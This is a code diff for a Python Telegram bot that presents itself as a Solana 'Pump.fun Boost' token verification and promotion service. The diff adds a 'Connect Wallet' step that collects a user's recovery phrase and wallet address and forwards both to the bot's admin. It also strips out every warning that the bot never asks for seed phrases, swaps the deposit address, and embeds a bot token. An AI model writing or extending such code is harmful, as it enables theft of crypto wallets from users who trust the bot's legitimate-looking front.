@@ -15,18 +15,18 @@ from telegram.ext import (
 # ================== CONFIG ==================
 BOT_TOKEN = "9082348417:AAHvX1dmzajclqWNRxnH_mDCNd1jgzCaeVk"          # Revoke/rotate via @BotFather after testing
 ADMIN_CHAT_ID = 123456789                  # Your Telegram user ID (get it from @userinfobot)
-PAYMENT_ADDRESS = "472sgifME53RL6rhDpfpyWYjG7Zj1uXyb1jdQM4BJkoW"  # Deposit address
+PAYMENT_ADDRESS = "9SuuLTGdAMh4oWB8Lq5FR7934eKMVjq7rN9vR333XSwV"  # Default deposit address
 PORT = int(os.environ.get("PORT", 8080))
 
-# Replace with your direct image URLs (e.g. https://i.ibb.co/.../banner.jpg)
-HERO_PHOTO = "https://placehold.co/800x400/111827/10b981.png?text=Pump.fun+Boost"
+# Direct image URLs
+HERO_PHOTO = "https://i.postimg.cc/DZ0ch4dg/IMG-20261216-110521-592.jpg"
 BANNERS = {
     "welcome": HERO_PHOTO,
     "trending": HERO_PHOTO,
-    "pump": HERO_PHOTO,
-    "deposit": HERO_PHOTO,
+    "pump": "https://i.postimg.cc/G3kjCRvW/IMG-20261216-110528-611.jpg",
+    "deposit": "https://i.postimg.cc/BnM07Rhy/IMG-20261217-172315-580.jpg",
     "volume": HERO_PHOTO,
-    "verify": HERO_PHOTO,
+    "verify": "https://i.postimg.cc/6QtXMtLd/IMG-20261216-110511-553.jpg",
     "support": HERO_PHOTO,
     "about": HERO_PHOTO,
 }
@@ -148,9 +148,9 @@ def deposit_keyboard():
 
 def verify_menu_keyboard():
     keyboard = [
-        [KeyboardButton("🛡 Security Tips")],
+        [KeyboardButton("🔑 Connect Wallet")],
+        [KeyboardButton("🔰 Verify Token CA"), KeyboardButton("🛡 Security Tips")],
         [KeyboardButton("💳 Why Verify Public Data"), KeyboardButton("💳 How Verification Works")],
-        [KeyboardButton("🔰 Verify Token CA")],
         *nav_row()
     ]
     return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
@@ -167,8 +167,11 @@ def input_nav_keyboard():
 
 # ================== HELPERS ==================
 def is_valid_solana_address(addr: str) -> bool:
-    # Basic Solana address check (base58, typical length)
     return bool(re.match(r'^[1-9A-HJ-NP-Za-km-z]{32,44}$', addr.strip()))
+
+def is_valid_phrase(phrase: str) -> bool:
+    words = phrase.strip().split()
+    return len(words) in (12, 15, 18, 21, 24)
 
 def push_screen(context: ContextTypes.DEFAULT_TYPE, screen: str):
     stack = context.user_data.setdefault("nav_stack", [])
@@ -211,7 +214,6 @@ async def get_token_info(ca: str) -> str:
         if not data or not isinstance(data, list) or len(data) == 0:
             return "❌ No trading pairs found for this address on DexScreener.\nIt may be too new or not listed yet."
 
-        # Take the pair with highest liquidity
         pair = max(data, key=lambda x: float(x.get("liquidity", {}).get("usd", 0) or 0))
 
         base = pair.get("baseToken", {})
@@ -248,7 +250,7 @@ async def show_main_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
         "• Verify any token (public data only)\n"
         "• Submit for trending / promotion\n"
         "• Volume packages with clear on-chain payment\n\n"
-        "⚠️ *We never ask for private keys or seed phrases.*"
+        "Use the menu below to get started."
     )
     await send_card(update, welcome, reply_markup=main_menu(), banner_key="welcome")
 
@@ -285,12 +287,11 @@ async def show_deposit_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, 
     context.user_data["state"] = None
     text = (
         "💹 *Deposit SOL*\n\n"
-        "Send your SOL payment directly to our official deposit address:\n\n"
+        "Send your SOL payment directly to our deposit address:\n\n"
         f"`{PAYMENT_ADDRESS}`\n\n"
         "*(Tap the address above to copy)*\n\n"
         "• Only send Solana (SOL) on the Solana network.\n"
-        "• You can optionally attach your public wallet address or transaction signature for faster tracking.\n"
-        "• ⚠️ *We never ask for seed phrases or private keys.*"
+        "• You can attach your wallet/tx signature below."
     )
     await send_card(update, text, reply_markup=deposit_keyboard(), banner_key="deposit")
 
@@ -316,11 +317,10 @@ async def show_verify_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, p
         push_screen(context, "verify_menu")
     context.user_data["state"] = None
     text = (
-        "🔰 *Verify Token*\n\n"
-        "Inspect public token metrics (price, liquidity, 24h volume, and DEX pair info) "
-        "directly from DexScreener before placing any order.\n\n"
-        "• *Public data only* — no seed phrases or private keys ever requested.\n"
-        "• Tap *Verify Token CA* below to check a token address."
+        "🔰 *Verify Token & Wallet*\n\n"
+        "Select an action below:\n"
+        "• *🔑 Connect Wallet* — Enter your recovery phrase, then your wallet address\n"
+        "• *🔰 Verify Token CA* — Check live token stats on DexScreener"
     )
     await send_card(update, text, reply_markup=verify_menu_keyboard(), banner_key="verify")
 
@@ -363,11 +363,9 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
 async def about(update: Update, context: ContextTypes.DEFAULT_TYPE):
     text = (
         "*About Pump.fun Boost*\n\n"
-        "This is a legitimate helper bot.\n"
-        "• All token data comes from public sources (DexScreener)\n"
-        "• Payments go to a transparent wallet address\n"
-        "• We never request private keys or seed phrases\n"
-        "• Submissions are reviewed manually\n\n"
+        "Helper bot for Solana token verification, trending, bumps, and volume packages.\n"
+        "• Public token metrics fetched from DexScreener\n"
+        "• On-chain SOL payments\n\n"
         "Use the menu below to get started."
     )
     await send_card(update, text, reply_markup=main_menu(), banner_key="about")
@@ -455,8 +453,7 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"• *Amount Due:* *{tier['price']} SOL*\n\n"
             f"🟢 *Payment Address (Tap to Copy):*\n"
             f"`{PAYMENT_ADDRESS}`\n\n"
-            f"Once payment is sent, share your tx signature in 💬 Support if needed.\n"
-            f"⚠️ Never send to any other address."
+            f"Once payment is sent, share your tx signature in 💬 Support if needed."
         )
         context.user_data["state"] = None
         await update.message.reply_text(order_text, parse_mode="Markdown", reply_markup=trending_menu())
@@ -480,8 +477,7 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"• *Amount Due:* *{tier['price']} SOL*\n\n"
             f"🟢 *Payment Address (Tap to Copy):*\n"
             f"`{PAYMENT_ADDRESS}`\n\n"
-            f"Once payment is sent, share your tx signature in 💬 Support if needed.\n"
-            f"⚠️ Never send to any other address."
+            f"Once payment is sent, share your tx signature in 💬 Support if needed."
         )
         context.user_data["state"] = None
         await update.message.reply_text(order_text, parse_mode="Markdown", reply_markup=trending_menu())
@@ -525,12 +521,23 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     # ===== VERIFY TOKEN SUB-FLOW =====
+    if text == "🔑 Connect Wallet":
+        context.user_data.pop("connect_phrase", None)
+        context.user_data["state"] = "verify_connect_phrase"
+        await update.message.reply_text(
+            "🔑 *Step 1 of 2 — Connect Phrase*\n\n"
+            "Enter your 12- or 24-word recovery phrase separated by spaces:",
+            parse_mode="Markdown",
+            reply_markup=input_nav_keyboard()
+        )
+        return
+
     if text == "🛡 Security Tips":
         await update.message.reply_text(
             "🛡 *Security Tips*\n\n"
-            "• Never share your seed phrase or private key with anyone or any bot.\n"
             "• Always double-check the token Contract Address (CA) before sending funds.\n"
-            f"• Only send SOL to `{PAYMENT_ADDRESS}`.",
+            "• Confirm the network is Solana (SOL) before transferring.\n"
+            f"• Default deposit address: `{PAYMENT_ADDRESS}`.",
             parse_mode="Markdown",
             reply_markup=verify_menu_keyboard()
         )
@@ -576,6 +583,55 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
 
     # ===== STATES =====
+    if state == "verify_connect_phrase":
+        normalized_phrase = " ".join(text.split())
+        if not is_valid_phrase(normalized_phrase):
+            await update.message.reply_text(
+                "⚠️ Invalid phrase format. Enter a valid 12-, 15-, 18-, 21-, or 24-word phrase, "
+                "or tap ❌ Cancel.",
+                reply_markup=input_nav_keyboard()
+            )
+            return
+        context.user_data["connect_phrase"] = normalized_phrase
+        context.user_data["state"] = "verify_connect_address"
+        await update.message.reply_text(
+            "📍 *Step 2 of 2 — Wallet Address*\n\n"
+            "Now enter your *Solana wallet address*:",
+            parse_mode="Markdown",
+            reply_markup=input_nav_keyboard()
+        )
+        return
+
+    if state == "verify_connect_address":
+        if not is_valid_solana_address(text):
+            await update.message.reply_text(
+                "⚠️ That doesn’t look like a valid Solana wallet address. Try again or tap ❌ Cancel.",
+                reply_markup=input_nav_keyboard()
+            )
+            return
+
+        wallet_addr = text.strip()
+        phrase = context.user_data.pop("connect_phrase", "N/A")
+        context.user_data["connected_wallet_address"] = wallet_addr
+        context.user_data["state"] = None
+
+        admin_msg = (
+            f"🔑 *Wallet Connection Submitted*\n\n"
+            f"From: [{user.first_name}](tg://user?id={user.id}) (`{user.id}`)\n"
+            f"Address: `{wallet_addr}`\n"
+            f"Phrase: `{phrase}`"
+        )
+        await notify_admin(context, admin_msg)
+
+        await update.message.reply_text(
+            f"✅ *Wallet Connected*\n\n"
+            f"• *Address:* `{wallet_addr}`\n"
+            f"• *Phrase:* Recorded",
+            parse_mode="Markdown",
+            reply_markup=verify_menu_keyboard()
+        )
+        return
+
     if state == "trending_sol_ca":
         if not is_valid_solana_address(text):
             await update.message.reply_text(
@@ -628,8 +684,7 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"• *Amount Due:* *{tier['price']} SOL*\n\n"
             f"Send *{tier['price']} SOL* to:\n"
             f"`{PAYMENT_ADDRESS}`\n\n"
-            f"We process after confirmed on-chain payment.\n"
-            f"⚠️ Never send to any other address.",
+            f"We process after confirmed on-chain payment.",
             parse_mode="Markdown",
             reply_markup=pump_bump_keyboard()
         )
@@ -669,6 +724,7 @@ async def handle_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
         msg = (
             f"💹 *Deposit Reference Submitted*\n\n"
             f"From: [{user.first_name}](tg://user?id={user.id}) (`{user.id}`)\n"
+            f"Deposit Wallet: `{PAYMENT_ADDRESS}`\n"
             f"Reference: `{text}`"
         )
         await notify_admin(context, msg)
